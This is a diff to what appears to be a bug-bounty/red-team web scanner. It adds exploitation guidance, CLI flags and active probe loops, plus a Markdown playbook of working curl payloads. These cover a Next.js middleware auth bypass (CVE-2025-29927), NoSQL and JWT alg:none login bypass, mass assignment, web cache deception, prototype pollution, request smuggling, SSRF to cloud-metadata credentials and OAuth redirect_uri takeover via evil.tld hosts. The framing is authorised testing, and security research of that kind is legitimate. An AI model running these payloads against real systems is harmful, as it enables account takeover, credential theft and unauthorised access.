+    "oauth-redirect":      ("T1550 Use Alternate Auth Material","A01:2021 Broken Access Control",   "WSTG-ATHZ-04"),
+    "aspnet":              ("T1190 Exploit Public-Facing App",  "A05:2021 Security Misconfig",      "WSTG-CONF-02"),
     "cve-feed":            ("T1595.002 Vulnerability Scanning", "A06:2021 Vulnerable Components",   "WSTG-INFO-09"),
 }
 
@@ -4057,6 +4571,48 @@ def exploitation_for(f: dict, domain: str) -> dict:
              ("Stored: show it executes for a DIFFERENT user/session than the one who injected it."
               if stored else "If reflected, check it is not Self-XSS — it must fire without the victim pasting anything.")])
 
+    if cat == "nextjs-mw-bypass":
+        return _exp("yes", "Authentication/authorization bypass — reach routes the middleware was the only thing "
+                           "guarding (admin panels, authed APIs, internal pages). Critical if it exposes admin/data.",
+            [f'Confirm: curl -si -H "x-middleware-subrequest: middleware" "{url}"  (gated → 200 content)',
+             "Walk every middleware-gated route you found (admin, dashboard, /api/* behind auth) with the header set.",
+             "Impact proof = screenshot the protected page/data served WITHOUT a session, plus the decoy-header 403 "
+             "side-by-side. Escalate severity to the sensitivity of what you reach (admin = Critical)."])
+
+    if cat == "nosqli":
+        return _exp("yes", "Authentication bypass / data exfiltration via MongoDB-style operator injection — "
+                           "logging in with no password is a Critical ATO primitive.",
+            [f'Re-run the exact PoC request and show a valid session/token comes back: {f.get("command") or url}',
+             "Prove it reaches a REAL account (not a throwaway) — screenshot authed content as that user.",
+             "Escalate: {\"$ne\":null} on an email field can enumerate/lock any account; note the blast radius."])
+
+    if cat == "mass-assignment":
+        return _exp("yes", "Privilege escalation / horizontal takeover — the client set a field the server trusts "
+                           "(role/is_admin/verified). Classic API1/API3, usually High–Critical.",
+            [f'As your low-priv account, send the write and then RE-READ the object: {f.get("command") or url}',
+             "Impact proof = the privileged field actually stuck (admin/true) on re-read, or you wrote another "
+             "user's object by setting its id.",
+             "Escalate: exercise a function the new privilege unlocks (reach an admin-only route) and screenshot it."])
+
+    if cat == "oauth-redirect":
+        return _exp("yes", "OAuth account takeover — the authorization code/token is delivered to a host you "
+                           "control, so you log in as the victim.",
+            [f'Confirm the authorize endpoint redirects to your host: {f.get("command") or url}',
+             "Build the victim link (your redirect_uri), get a logged-in victim to open it; capture the code at your host.",
+             "Exchange the code for a token (or it IS the token in the fragment) and show victim-account access. "
+             "A redirect with no code is only Medium until you capture a real victim's code."])
+
+    if cat == "aspnet":
+        if "__viewstate" in (f.get("title","").lower()):
+            return _exp("manual", "MAC-less ViewState → .NET deserialization RCE, but ONLY if MAC is off / machineKey leaks.",
+                ["Grab __VIEWSTATE + __VIEWSTATEGENERATOR; try ysoserial.net -p ViewState with the generator.",
+                 "Submit the tampered ViewState; a 500 deserialisation error or OOB callback confirms. No MAC bypass = not reportable."])
+        return _exp("yes", "ASP.NET diagnostics disclosure — other users' requests, cookies and stack traces "
+                           "(session theft / internal detail leak).",
+            [f'Open {url} and capture a request row that shows another user\'s cookie / token / PII.',
+             "ELMAH: page through the error log for exceptions leaking connection strings, secrets, internal paths.",
+             "Report the concrete sensitive data you can read, not just that the endpoint exists."])
+
     if cat == "graphql":
         return _exp("manual", "Schema disclosure → find unauth mutations / IDOR; batching → brute/rate-limit bypass.",
             ['Dump schema, then enumerate mutations and sensitive queries.',
@@ -4087,6 +4643,14 @@ def exploitation_for(f: dict, domain: str) -> dict:
         return _exp("no", "Bucket name resolves but access is denied (403) — the bucket is private. "
                           "Informational: confirms naming, not a standalone bug.",
             ["Re-test periodically / with other regions; only reportable if it becomes readable or writable."])
+
+    if cat == "cache-deception":
+        return _exp("manual", "A victim's authenticated page cached and served to an attacker — session/PII/CSRF-token "
+                              "theft. Reportable only once you show PER-USER content is cached (not public content).",
+            [f'Log in as victim, visit {url} (the .css/path-confused URL) in the victim session.',
+             "In a SEPARATE unauthenticated browser, request the SAME URL — do you receive the victim's page/data?",
+             "Impact proof = the attacker (no session) reads the victim's private content from cache. "
+             "Public/identical-for-everyone content is NOT reportable."])
 
     if cat == "cache-poison":
         return _exp("manual", "Persistent XSS/redirect served to other users via the shared cache.",
@@ -5188,6 +5752,95 @@ for p in '{{{{7*7}}}}' '${{7*7}}' '<%= 7*7 %>' '#{{7*7}}' '{{{{7*"7"}}}}' ; do
 
 ---
 
+## 3b. Modern & 2024–2026 techniques (the gaps a scanner can only point at)
+
+### Next.js middleware auth bypass — CVE-2025-29927 (if the stack is Next.js)
+```bash
+# A route gated ONLY by middleware (auth redirect / 401 / 403) becomes reachable by
+# claiming the request is an internal middleware subrequest. Walk the value set:
+for v in middleware src/middleware pages/_middleware \
+         middleware:middleware:middleware:middleware:middleware \
+         src/middleware:src/middleware:src/middleware:src/middleware:src/middleware ; do
+  curl -sk -o /dev/null -w "$v -> %{{http_code}}\\n" -H "x-middleware-subrequest: $v" {base_url}/dashboard
+done
+# PROOF: a gated route (302→login / 401 / 403) returns 200 WITH the protected body,
+# while a decoy value (x-middleware-subrequest: nope) still returns the gate.
+# Fixed in 15.2.3 / 14.2.25 / 13.5.9 / 12.3.5. (`--nextjs-bypass` auto-confirms this.)
+```
+
+### Web cache deception
+```bash
+P={base_url}/account                       # a dynamic, per-user page
+m=$(head -c6 /dev/urandom | xxd -p)
+curl -si "$P/$m.css" | grep -iE 'cache-control|cf-cache-status|x-cache|age'   # cacheable?
+diff <(curl -s "$P") <(curl -s "$P/$m.css") && echo "SAME BODY = static suffix ignored (path confusion)"
+# PROOF: log in as victim, hit $P/$m.css; then from a CLEAN browser hit the same URL —
+# if the victim's page comes back from cache, that's the bug. Variants to try:
+#   $P%2f$m.css   $P;$m.css   $P/%2e%2e/$m.css
+```
+
+### Server-side prototype pollution (Node / Express)
+```bash
+# 'json spaces' gadget — pollutes Object.prototype process-wide, so a LATER clean
+# request is affected (that persistence is the proof; authorised targets only):
+curl -s "{base_url}/api?__proto__[json spaces]=10" >/dev/null
+curl -s "{base_url}/api" | head -c 120     # now indented by 10 spaces = POLLUTED
+# Other oracles: ?__proto__[status]=510 (next error becomes 510) · JSON body
+# {{"__proto__":{{"x":"y"}}}} · a reflected config key flipping. (`--active` auto-confirms.)
+```
+
+### HTTP request smuggling / desync (raw sockets — NOT auto-run, confirm in Burp)
+```bash
+# httpx cannot desync; use Burp 'HTTP Request Smuggler' or h2cSmuggler. CL.TE timing probe:
+printf 'POST / HTTP/1.1\\r\\nHost: {domain}\\r\\nContent-Length: 4\\r\\nTransfer-Encoding: chunked\\r\\n\\r\\n1\\r\\nZ\\r\\nQ' | \\
+  openssl s_client -quiet -connect {domain}:443 2>/dev/null
+# H2.CL / H2.TE downgrade: HTTP/2 with a bogus content-length; watch for a poisoned
+# socket. PROOF = a request YOU didn't send surfaces in another user's response, or a
+# reliable delay ONLY on the desync path. Never test on shared infra you can't isolate.
+```
+
+### SSRF → cloud metadata, incl. AWS IMDSv2 (two-step)
+```bash
+# IMDSv1 (one GET) — still common:
+#   {base_url}/fetch?url=http://169.254.169.254/latest/meta-data/iam/security-credentials/<role>
+# IMDSv2 needs a PUT for a token, then a GET with that token header — only reachable
+# if the SSRF sink lets you set method+headers (full-request / gopher), e.g.:
+#   gopher://169.254.169.254:80/_PUT%20/latest/api/token%20HTTP/1.1%0d%0aX-aws-ec2-metadata-token-ttl-seconds:%2021600%0d%0a%0d%0a
+#   then: GET /latest/meta-data/... with 'X-aws-ec2-metadata-token: <token>'
+# GCP: header 'Metadata-Flavor: Google' · Azure: 'Metadata: true' (+ ?api-version=)
+# Encodings that slip filters: 169.254.169.254 → 2852039166 / 0251.0376.0251.0376 / [::ffff:a9fe:a9fe]
+# PROOF = the credential/JSON body returned to you (or an OOB hit). A reachable
+# metadata IP alone is not proof.
+```
+
+### JWT alg:none / alg-confusion replay (your own token)
+```bash
+H=$(printf '{{"alg":"none","typ":"JWT"}}' | base64 | tr '+/' '-_' | tr -d '=')
+P=$(printf '{{"sub":"admin","role":"admin"}}' | base64 | tr '+/' '-_' | tr -d '=')
+curl -si {base_url}/api/me -H "Authorization: Bearer $H.$P."    # 200 + admin = bypass
+# RS→HS confusion: sign with the server's PUBLIC key bytes as the HS256 secret (jwt_tool -X k).
+```
+
+### Mass assignment / BOLA write (two accounts)
+```bash
+curl -si {base_url}/api/account -X PATCH -H 'Content-Type: application/json' -b 'session=LOWPRIV' \\
+  -d '{{"role":"admin","is_admin":true,"isAdmin":true,"verified":true,"plan":"enterprise","user_id":1}}'
+# PROOF: re-read your profile — did any privileged field stick, or did you reach another
+# user's object by id? Run with --cookie + --cookie-lowpriv to auto-diff two identities.
+```
+
+### OAuth redirect_uri / state (if an authorize endpoint exists)
+```bash
+#   &redirect_uri=https://evil.tld                         (foreign host)
+#   &redirect_uri=https://{domain}.evil.tld                (suffix trick)
+#   &redirect_uri=https://{domain}/callback/../../evil     (path traversal)
+#   &redirect_uri=https://{domain}@evil.tld                (userinfo trick)
+# Also: missing/unchecked `state` = login CSRF; PKCE downgrade (drop code_challenge).
+# PROOF = the auth code / token delivered to a host you control.
+```
+
+---
+
 ## 4. Red-team chaining matrix (don't report the left column alone — build the chain)
 | Standalone (≈ nothing) | Chain with | Result |
 |---|---|---|
@@ -5244,6 +5897,16 @@ def main():
                     help="Reflected-XSS surface: canary + metachar reflection matrix (HTTP-only lead)")
     ap.add_argument("--access-bypass",        action="store_true", dest="access_bypass",
                     help="On 401/403 endpoints, try path-normalisation (dot-encoding / ..;) + X-Forwarded-* spoofs for a 200")
+    ap.add_argument("--nextjs-bypass",        action="store_true", dest="nextjs_bypass",
+                    help="Test Next.js middleware auth bypass (CVE-2025-29927) via x-middleware-subrequest on gated routes (aggressive/redteam)")
+    ap.add_argument("--nosqli-auth",          action="store_true", dest="nosqli_auth",
+                    help="NoSQL operator-injection auth bypass on JSON login endpoints (--active; aggressive/redteam)")
+    ap.add_argument("--mass-assign",          action="store_true", dest="mass_assign",
+                    help="Mass-assignment probe on account/profile endpoints (needs --active + --cookie-lowpriv)")
+    ap.add_argument("--oauth-test",           action="store_true", dest="oauth_test",
+                    help="Active OAuth redirect_uri validation-bypass test on discovered authorize endpoints")
+    ap.add_argument("--aspnet",               action="store_true", dest="aspnet",
+                    help="ASP.NET surface: trace.axd/elmah.axd exposure + __VIEWSTATE MAC-less lead")
     ap.add_argument("--tls-downgrade",        action="store_true", dest="tls_downgrade",
                     help="Flag https endpoints that 3xx-redirect to cleartext http://")
     ap.add_argument("--content",              action="store_true",
@@ -5337,6 +6000,7 @@ def main():
         args.full = True
         args.manual = args.tools = args.deep = args.content = True
         args.access_bypass = args.tls_downgrade = True
+        args.nextjs_bypass = args.nosqli_auth = args.mass_assign = args.oauth_test = args.aspnet = True
         args.all_hosts = True
 
     # --full enables every module
@@ -5346,6 +6010,7 @@ def main():
         args.race = args.idor = args.lfi_xxe = args.wayback = args.param_mine = True
         args.cve = args.idn = args.cache_poison = args.lib_versions = True
         args.access_bypass = args.tls_downgrade = args.xss = True
+        args.nextjs_bypass = args.nosqli_auth = args.mass_assign = args.oauth_test = args.aspnet = True
         args.manual = args.tools = args.deep = args.cve_feed = args.content = True
 
     # --deep needs the discovery modules to have something to test
@@ -5684,6 +6349,7 @@ def main():
         console.print("\n[bold]17b. Cache Poisoning Probe[/bold]" if HAS_RICH else "\n17b. Cache Poisoning")
         for url in scan_urls[:3]:
             for cf in detect_cache_poisoning(url): all_findings.append(cf)
+            for wf in detect_web_cache_deception(url): all_findings.append(wf)
 
     # 17c. Outdated front-end libraries (retire.js-lite)
     if args.lib_versions:
@@ -5697,6 +6363,18 @@ def main():
         ac_targets = list(dict.fromkeys(cov_hosts + [lh["url"] for lh in live]))
         for url in ac_targets:
             for bf in detect_access_control_bypass(url): all_findings.append(bf)
+
+    # 17d-ii. Next.js middleware auth bypass (CVE-2025-29927)
+    if getattr(args, "nextjs_bypass", False):
+        console.print("\n[bold]17d-ii. Next.js Middleware Bypass (CVE-2025-29927)[/bold]"
+                      if HAS_RICH else "\n17d-ii. Next.js Middleware Bypass")
+        _NEXT_GATED_PATHS = ["/dashboard", "/admin", "/account", "/settings", "/profile",
+                             "/api/me", "/api/user", "/app", "/home", "/api/auth/session"]
+        mw_candidates = list(dict.fromkeys(cov_hosts + [lh["url"] for lh in live]))
+        for _h in cov_hosts[:3]:
+            mw_candidates += [_h.rstrip("/") + p for p in _NEXT_GATED_PATHS]
+        for url in list(dict.fromkeys(mw_candidates))[:48]:
+            for nf in detect_nextjs_middleware_bypass(url): all_findings.append(nf)
 
     # 17e. HTTPS → cleartext HTTP downgrade
     if getattr(args, "tls_downgrade", False):
@@ -5800,6 +6478,53 @@ def main():
         for u in dtargets[:20]:
             for xf in detect_reflected_xss(u): all_findings.append(xf)
             for sf in detect_ssti(u):          all_findings.append(sf)
+
+    # 19c. Modern auth / active probes — NoSQLi login bypass, mass assignment,
+    #      OAuth redirect_uri, ASP.NET surface. Each fn is confirmation-gated.
+    def _abs_url(ep):
+        if ep.startswith("http"):
+            return ep
+        if ep.startswith("/"):
+            return base_url.rstrip("/") + ep
+        return None
+    _disc = [u for u in ([_abs_url(e) for e in (result.endpoints or [])] + list(scan_urls)) if u]
+
+    if getattr(args, "nosqli_auth", False):
+        console.print("\n[bold]19c. NoSQL Login Bypass[/bold]" if HAS_RICH else "\n19c. NoSQL Login Bypass")
+        login_c = [u for u in _disc if re.search(r"(login|sign[_-]?in|authenticate|/session)", u, re.I)]
+        for _h in cov_hosts[:2]:
+            login_c += [_h.rstrip("/") + p for p in
+                        ("/api/login", "/login", "/api/auth/login", "/api/signin", "/auth/login",
+                         "/api/session", "/api/sessions", "/api/users/login", "/rest/user/login")]
+        for u in list(dict.fromkeys(login_c))[:24]:
+            for nf in detect_nosqli_auth_bypass(u): all_findings.append(nf)
+
+    if getattr(args, "mass_assign", False):
+        if not (HTTP_CFG.get("active") and HTTP_CFG.get("lowpriv_headers")):
+            console.print("  [dim]--mass-assign skipped: needs --active + --cookie-lowpriv[/dim]"
+                          if HAS_RICH else "  --mass-assign skipped (needs --active + --cookie-lowpriv)")
+        else:
+            console.print("\n[bold]19c-ii. Mass Assignment[/bold]" if HAS_RICH else "\n19c-ii. Mass Assignment")
+            acct_c = [u for u in _disc if re.search(r"(account|profile|/me\b|/user|settings)", u, re.I)]
+            for _h in cov_hosts[:2]:
+                acct_c += [_h.rstrip("/") + p for p in
+                           ("/api/me", "/api/account", "/api/profile", "/api/user", "/api/users/me",
+                            "/me", "/account", "/api/settings")]
+            for u in list(dict.fromkeys(acct_c))[:16]:
+                for mf in detect_mass_assignment(u): all_findings.append(mf)
+
+    if getattr(args, "oauth_test", False):
+        console.print("\n[bold]19c-iii. OAuth redirect_uri[/bold]" if HAS_RICH else "\n19c-iii. OAuth redirect_uri")
+        oauth_c = [u for u in (_disc + list(result.oauth_params or []))
+                   if isinstance(u, str) and re.search(r"(authorize|/oauth)", u, re.I)
+                   and re.search(r"client_id|response_type", u, re.I)]
+        for u in list(dict.fromkeys(oauth_c))[:12]:
+            for of in detect_oauth_redirect_uri(u): all_findings.append(of)
+
+    if getattr(args, "aspnet", False):
+        console.print("\n[bold]19c-iv. ASP.NET Surface[/bold]" if HAS_RICH else "\n19c-iv. ASP.NET Surface")
+        for _h in cov_hosts[:4]:
+            for af in detect_aspnet_surface(_h): all_findings.append(af)
 
     # 20. S3
     if args.s3:
